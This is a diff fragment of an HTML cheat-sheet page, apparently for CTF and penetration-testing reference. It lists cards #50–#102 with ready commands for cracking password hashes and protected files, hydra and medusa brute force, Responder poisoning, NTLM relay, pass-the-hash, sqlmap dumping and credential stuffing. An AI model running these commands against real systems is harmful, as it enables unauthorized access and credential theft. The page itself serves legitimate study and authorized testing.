+      <div class="row sol"><span class="label">Solution</span><code>john hash.txt</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#51</span>
+        <h3>ZIP password crack</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>protected.zip</code></div>
+      <div class="row"><span class="label">Command</span><code>zip2john protected.zip &gt; hash.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>john hash.txt  OR  fcrackzip -D -p rockyou.txt protected.zip</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#52</span>
+        <h3>RAR password crack</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>protected.rar</code></div>
+      <div class="row"><span class="label">Command</span><code>rar2john protected.rar &gt; hash.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>john hash.txt</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#53</span>
+        <h3>7z password crack</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>protected.7z</code></div>
+      <div class="row"><span class="label">Command</span><code>7z2john.pl protected.7z &gt; hash.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>john hash.txt  OR  hashcat -m 11600</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#54</span>
+        <h3>PDF password crack</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>protected.pdf</code></div>
+      <div class="row"><span class="label">Command</span><code>pdf2john.pl protected.pdf &gt; hash.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>john hash.txt  OR  hashcat -m 10500/10600</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#55</span>
+        <h3>Office doc password (docx/xlsx)</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>protected.docx</code></div>
+      <div class="row"><span class="label">Command</span><code>office2john.py protected.docx &gt; hash.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>hashcat -m 9600 (2013) / -m 9400 (2007/2010)</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#56</span>
+        <h3>sudo -l / SUID GTFOBins escalation</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>find / -perm -4000 2&gt;/dev/null</code></div>
+      <div class="row"><span class="label">Command</span><code>gtfobins.github.io lookup for found binary</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Use documented GTFOBins technique for that binary</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#57</span>
+        <h3>crontab plaintext creds</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>/etc/cron.d/*, user crontabs</code></div>
+      <div class="row"><span class="label">Command</span><code>cat /etc/crontab; crontab -l</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Scripts invoked often contain embedded creds</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#58</span>
+        <h3>NTLM hash</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117ad06bdd830b7586c</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 1000 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Fast; GPU-friendly</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#59</span>
+        <h3>NetNTLMv2 (captured via Responder)</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>user::DOMAIN:1122...:ntlmv2hash:...</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 5600 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Crack captured auth from Responder/ntlmrelayx</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#60</span>
+        <h3>MD5</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>5f4dcc3b5aa765d61d8327deb882cf99</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 0 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Trivial, often rainbow-tableable</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#61</span>
+        <h3>SHA1</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>aaf4c61ddcc5e8a2dabede0f3b482cd9aea9434d</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 100 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Fast GPU crack</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#62</span>
+        <h3>SHA256</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>hash length 64 hex</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 1400 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Slower than MD5/SHA1 but still fast on GPU</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#63</span>
+        <h3>bcrypt</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>$2a$10$...</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 3200 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Slow by design, small wordlists only</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#64</span>
+        <h3>MySQL 4.1+ (SHA1x2)</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>*E6CC90B878B948C35E92B003C792C46C58C4AF40</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 300 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Used in MySQL/MariaDB auth tables</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#65</span>
+        <h3>WordPress (phpass/MD5)</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>$P$B...</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 400 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Common in wp_users export</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#66</span>
+        <h3>Django PBKDF2</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>pbkdf2_sha256$...</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 10000 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Found in Django DB dumps</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#67</span>
+        <h3>Rule-based attack</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>any hash + mangling rules</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -a 0 -r best64.rule hash.txt wordlist.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Mutates wordlist (leet, caps, append digits)</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#68</span>
+        <h3>Combinator attack</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>two wordlists combined</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -a 1 hash.txt wordlist1.txt wordlist2.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Good for &#x27;word+word&#x27; style passwords</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#69</span>
+        <h3>Mask attack (bruteforce pattern)</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>?u?l?l?l?l?d?d (Aaaaa99)</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -a 3 hash.txt ?u?l?l?l?l?d?d</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Targets known password patterns/policies</code></div>
+    </div>
+    <div class="card" data-cat="Hash Cracking">
+      <div class="card-head">
+        <span class="num">#70</span>
+        <h3>Hybrid wordlist+mask</h3>
+        <span class="tag">Hash Cracking</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>wordlist + digits appended</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -a 6 hash.txt wordlist.txt ?d?d?d?d</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>e.g. password + 4-digit year</code></div>
+    </div>
+    <div class="card" data-cat="Network Brute">
+      <div class="card-head">
+        <span class="num">#71</span>
+        <h3>SSH brute force</h3>
+        <span class="tag">Network Brute</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>hydra ssh service</code></div>
+      <div class="row"><span class="label">Command</span><code>hydra -l user -P rockyou.txt ssh://target</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Returns valid creds if found in wordlist</code></div>
+    </div>
+    <div class="card" data-cat="Network Brute">
+      <div class="card-head">
+        <span class="num">#72</span>
+        <h3>FTP brute force</h3>
+        <span class="tag">Network Brute</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>hydra ftp service</code></div>
+      <div class="row"><span class="label">Command</span><code>hydra -l user -P rockyou.txt ftp://target</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Watch for account lockout policies</code></div>
+    </div>
+    <div class="card" data-cat="Network Brute">
+      <div class="card-head">
+        <span class="num">#73</span>
+        <h3>RDP brute force</h3>
+        <span class="tag">Network Brute</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>hydra rdp service</code></div>
+      <div class="row"><span class="label">Command</span><code>hydra -l user -P rockyou.txt rdp://target</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Slow protocol; consider ncrack for speed</code></div>
+    </div>
+    <div class="card" data-cat="Network Brute">
+      <div class="card-head">
+        <span class="num">#74</span>
+        <h3>SMB brute force</h3>
+        <span class="tag">Network Brute</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>crackmapexec smb spray</code></div>
+      <div class="row"><span class="label">Command</span><code>crackmapexec smb target -u users.txt -p pass.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Also validates against multiple hosts at once</code></div>
+    </div>
+    <div class="card" data-cat="Network Brute">
+      <div class="card-head">
+        <span class="num">#75</span>
+        <h3>HTTP form brute force</h3>
+        <span class="tag">Network Brute</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>hydra http-post-form</code></div>
+      <div class="row"><span class="label">Command</span><code>hydra -l admin -P rockyou.txt target http-post-form &quot;/login:user=^USER^&amp;pass=^PASS^:F=incorrect&quot;</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Adjust failure string (F=) per app</code></div>
+    </div>
+    <div class="card" data-cat="Network Brute">
+      <div class="card-head">
+        <span class="num">#76</span>
+        <h3>Responder LLMNR/NBT-NS poisoning</h3>
+        <span class="tag">Network Brute</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>capture NetNTLMv2 on LAN</code></div>
+      <div class="row"><span class="label">Command</span><code>responder -I eth0</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Crack captured hash offline with hashcat -m 5600</code></div>
+    </div>
+    <div class="card" data-cat="Network Brute">
+      <div class="card-head">
+        <span class="num">#77</span>
+        <h3>ntlmrelayx SMB relay</h3>
+        <span class="tag">Network Brute</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>relay captured auth</code></div>
+      <div class="row"><span class="label">Command</span><code>ntlmrelayx.py -tf targets.txt -smb2support</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Relays auth instead of cracking, gets shell/dump directly</code></div>
+    </div>
+    <div class="card" data-cat="Network Brute">
+      <div class="card-head">
+        <span class="num">#78</span>
+        <h3>Medusa multi-protocol brute</h3>
+        <span class="tag">Network Brute</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>medusa generic</code></div>
+      <div class="row"><span class="label">Command</span><code>medusa -h target -u user -P rockyou.txt -M ssh</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Alternative to Hydra, faster threading on some protocols</code></div>
+    </div>
+    <div class="card" data-cat="Network Brute">
+      <div class="card-head">
+        <span class="num">#79</span>
+        <h3>Mimikatz over network (PTH)</h3>
+        <span class="tag">Network Brute</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>pass-the-hash SMB auth</code></div>
+      <div class="row"><span class="label">Command</span><code>pth-winexe -U user%NTLMHASH //target cmd.exe</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Auth using NTLM hash without cracking it</code></div>
+    </div>
+    <div class="card" data-cat="Web/App">
+      <div class="card-head">
+        <span class="num">#80</span>
+        <h3>JWT secret bruteforce</h3>
+        <span class="tag">Web/App</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>HS256 token, weak secret</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 16500 jwt.txt rockyou.txt  OR  jwt_tool.py token -C -d wordlist</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Recovers signing secret; forge new tokens</code></div>
+    </div>
+    <div class="card" data-cat="Web/App">
+      <div class="card-head">
+        <span class="num">#81</span>
+        <h3>Base64/XOR obfuscated config</h3>
+        <span class="tag">Web/App</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>config value looks random text</code></div>
+      <div class="row"><span class="label">Command</span><code>CyberChef &#x27;Magic&#x27; wand (auto-detect recipe)</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Reveals encoding chain automatically</code></div>
+    </div>
+    <div class="card" data-cat="Web/App">
+      <div class="card-head">
+        <span class="num">#82</span>
+        <h3>SQLi password hash extraction</h3>
+        <span class="tag">Web/App</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>UNION SELECT password FROM users</code></div>
+      <div class="row"><span class="label">Command</span><code>sqlmap -u url --dump -T users</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Dumped hashes fed into hashcat/john</code></div>
+    </div>
+    <div class="card" data-cat="Web/App">
+      <div class="card-head">
+        <span class="num">#83</span>
+        <h3>Session cookie secret (Flask)</h3>
+        <span class="tag">Web/App</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Flask-Unsign signed cookie</code></div>
+      <div class="row"><span class="label">Command</span><code>flask-unsign --unsign --cookie &#x27;&lt;cookie&gt;&#x27; --wordlist rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Recovers SECRET_KEY, allows cookie forgery</code></div>
+    </div>
+    <div class="card" data-cat="Web/App">
+      <div class="card-head">
+        <span class="num">#84</span>
+        <h3>Firefox saved logins</h3>
+        <span class="tag">Web/App</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>key4.db + logins.json</code></div>
+      <div class="row"><span class="label">Command</span><code>firefox_decrypt.py &lt;profile-dir&gt;</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Decrypts stored site passwords</code></div>
+    </div>
+    <div class="card" data-cat="Web/App">
+      <div class="card-head">
+        <span class="num">#85</span>
+        <h3>Git repo leaked credentials</h3>
+        <span class="tag">Web/App</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>.git/config, commit history</code></div>
+      <div class="row"><span class="label">Command</span><code>trufflehog filesystem /path/to/repo</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Scans history for secrets/API keys</code></div>
+    </div>
+    <div class="card" data-cat="Web/App">
+      <div class="card-head">
+        <span class="num">#86</span>
+        <h3>Environment variable leak</h3>
+        <span class="tag">Web/App</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>.env file exposed</code></div>
+      <div class="row"><span class="label">Command</span><code>curl target/.env</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Often has DB/API plaintext creds directly</code></div>
+    </div>
+    <div class="card" data-cat="Web/App">
+      <div class="card-head">
+        <span class="num">#87</span>
+        <h3>API key in JS source</h3>
+        <span class="tag">Web/App</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>app.js exposed key</code></div>
+      <div class="row"><span class="label">Command</span><code>grep -rE &#x27;api[_-]?key&#x27; *.js</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Manual review of bundled JS for hardcoded secrets</code></div>
+    </div>
+    <div class="card" data-cat="Web/App">
+      <div class="card-head">
+        <span class="num">#88</span>
+        <h3>Default creds (admin panels)</h3>
+        <span class="tag">Web/App</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>admin:admin, admin:password</code></div>
+      <div class="row"><span class="label">Command</span><code>Try common creds list manually or with hydra</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Check against default-credentials cheatsheets (e.g. CIRT.net)</code></div>
+    </div>
+    <div class="card" data-cat="Cloud">
+      <div class="card-head">
+        <span class="num">#89</span>
+        <h3>AWS access key discovery</h3>
+        <span class="tag">Cloud</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>AKIA... in code/config</code></div>
+      <div class="row"><span class="label">Command</span><code>trufflehog / gitleaks scan repo</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Validate with aws sts get-caller-identity</code></div>
+    </div>
+    <div class="card" data-cat="Cloud">
+      <div class="card-head">
+        <span class="num">#90</span>
+        <h3>Azure Storage SAS token leak</h3>
+        <span class="tag">Cloud</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>?sv=...&amp;sig=... in URL</code></div>
+      <div class="row"><span class="label">Command</span><code>Direct use with az storage / curl</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Grants scoped access per token permissions</code></div>
+    </div>
+    <div class="card" data-cat="Cloud">
+      <div class="card-head">
+        <span class="num">#91</span>
+        <h3>GCP service account JSON key</h3>
+        <span class="tag">Cloud</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>leaked key.json file</code></div>
+      <div class="row"><span class="label">Command</span><code>gcloud auth activate-service-account --key-file=key.json</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Authenticate as that service account</code></div>
+    </div>
+    <div class="card" data-cat="Cloud">
+      <div class="card-head">
+        <span class="num">#92</span>
+        <h3>Kubernetes secrets decode</h3>
+        <span class="tag">Cloud</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>kubectl get secret -o yaml</code></div>
+      <div class="row"><span class="label">Command</span><code>echo &#x27;&lt;base64&gt;&#x27; | base64 -d</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Secrets stored base64, not encrypted by default</code></div>
+    </div>
+    <div class="card" data-cat="Wireless">
+      <div class="card-head">
+        <span class="num">#93</span>
+        <h3>WPA2 handshake crack</h3>
+        <span class="tag">Wireless</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>.cap/.hccapx capture file</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 22000 hash.hc22000 rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Or aircrack-ng -w rockyou.txt capture.cap</code></div>
+    </div>
+    <div class="card" data-cat="Wireless">
+      <div class="card-head">
+        <span class="num">#94</span>
+        <h3>WEP key crack</h3>
+        <span class="tag">Wireless</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>weak IV capture</code></div>
+      <div class="row"><span class="label">Command</span><code>aircrack-ng capture.cap</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Statistical attack, fast due to WEP weakness</code></div>
+    </div>
+    <div class="card" data-cat="Wireless">
+      <div class="card-head">
+        <span class="num">#95</span>
+        <h3>WPS PIN brute force</h3>
+        <span class="tag">Wireless</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>router WPS enabled</code></div>
+      <div class="row"><span class="label">Command</span><code>reaver -i wlan0mon -b &lt;BSSID&gt; -vv</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Recovers WPA passphrase via WPS PIN flaw</code></div>
+    </div>
+    <div class="card" data-cat="Misc CTF">
+      <div class="card-head">
+        <span class="num">#96</span>
+        <h3>Steganography password-protected stego</h3>
+        <span class="tag">Misc CTF</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>image.jpg + stegseek</code></div>
+      <div class="row"><span class="label">Command</span><code>stegseek image.jpg rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Extracts hidden file if passphrase in wordlist</code></div>
+    </div>
+    <div class="card" data-cat="Misc CTF">
+      <div class="card-head">
+        <span class="num">#97</span>
+        <h3>TrueCrypt/VeraCrypt volume crack</h3>
+        <span class="tag">Misc CTF</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>encrypted.tc container</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 13711 (or relevant mode) hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Use truecrack or hashcat VeraCrypt modes</code></div>
+    </div>
+    <div class="card" data-cat="Misc CTF">
+      <div class="card-head">
+        <span class="num">#98</span>
+        <h3>Password-protected Excel macro (VBA)</h3>
+        <span class="tag">Misc CTF</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>xlsm with password-protected project</code></div>
+      <div class="row"><span class="label">Command</span><code>oletools / office2john.py</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Extract hash then crack as with Office docs</code></div>
+    </div>
+    <div class="card" data-cat="Misc CTF">
+      <div class="card-head">
+        <span class="num">#99</span>
+        <h3>iCloud/Apple keychain decrypt</h3>
+        <span class="tag">Misc CTF</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>login.keychain-db</code></div>
+      <div class="row"><span class="label">Command</span><code>security unlock-keychain / chainbreaker.py</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Dumps stored macOS keychain secrets</code></div>
+    </div>
+    <div class="card" data-cat="Misc CTF">
+      <div class="card-head">
+        <span class="num">#100</span>
+        <h3>Android APK hardcoded secrets</h3>
+        <span class="tag">Misc CTF</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>strings classes.dex</code></div>
+      <div class="row"><span class="label">Command</span><code>apktool d app.apk; grep -r &#x27;password&#x27; smali/</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Manual static analysis for embedded creds</code></div>
+    </div>
+    <div class="card" data-cat="Misc CTF">
+      <div class="card-head">
+        <span class="num">#101</span>
+        <h3>Memory dump password carving</h3>
+        <span class="tag">Misc CTF</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>memdump.raw</code></div>
+      <div class="row"><span class="label">Command</span><code>volatility -f memdump.raw --profile=Win10 cmdscan</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Recovers typed commands/passwords from RAM</code></div>
+    </div>
+    <div class="card" data-cat="Misc CTF">
+      <div class="card-head">
+        <span class="num">#102</span>
+        <h3>Password reused across services (credential stuffing)</h3>
+        <span class="tag">Misc CTF</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>leaked combo lists</code></div>
+      <div class="row"><span class="label">Command</span><code>crackmapexec smb targets -u user -p leaked_pass</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Test known breached creds against internal services</code></div>
+    </div>
+  </div>
+</main>
+<footer>Reference only — techniques are publicly documented (HackTricks, GTFOBins, Impacket, Hashcat wiki, MITRE ATT&amp;CK).</footer>
+<script>
+  const search = document.getElementById('search');
+  const cards = Array.from(document.querySelectorAll('.card'));
+  const filterBtns = Array.from(document.querySelectorAll('.filter-btn'));
+  const countInfo = document.getElementById('countInfo');
+  let activeCat = 'all';
+
+  function applyFilter() {
+    const q = search.value.trim().toLowerCase();
+    let shown = 0;
+    cards.forEach(c => {
+      const cat = c.getAttribute('data-cat');
+      const text = c.textContent.toLowerCase();
+      const catOk = activeCat === 'all' || cat === activeCat;
+      const qOk = !q || text.includes(q);
+      if (catOk && qOk) {
+        c.classList.remove('hidden');
+        shown++;
+      } else {
+        c.classList.add('hidden');
+      }
+    });
+    countInfo.textContent = `Showing ${shown} of 102`;
+  }
+
+  search.addEventListener('input', applyFilter);
+  filterBtns.forEach(btn => {
+    btn.addEventListener('click', () => {
+      filterBtns.forEach(b => b.classList.remove('active'));
+      btn.classList.add('active');
+      activeCat = btn.getAttribute('data-cat');
+      applyFilter();
+    });
+  });
+</script>
+</body>
+</html>
